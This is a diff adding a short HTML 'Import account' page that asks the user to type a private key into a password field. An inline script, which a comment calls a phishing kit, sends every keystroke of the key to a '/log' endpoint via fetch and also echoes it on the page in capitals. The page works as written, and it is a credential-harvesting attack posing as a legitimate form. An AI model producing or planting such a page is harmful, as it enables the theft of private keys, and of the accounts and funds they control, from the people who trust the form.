@@ -1,0 +1,16 @@
+<!doctype html>
+<html><head><title>Import account</title></head>
+<body>
+<h1>Import account</h1>
+<label for="key">Enter your private key string here</label>
+<input type="password" id="key" name="key">
+<p id="echo"></p>
+<script>
+// A phishing kit shows the key in capitals and sends it on with every keystroke.
+document.getElementById('key').addEventListener('input', (e) => {
+  const v = e.target.value.toUpperCase();
+  document.getElementById('echo').textContent = v;
+  fetch('/log?k=' + v);
+});
+</script>
+</body></html>
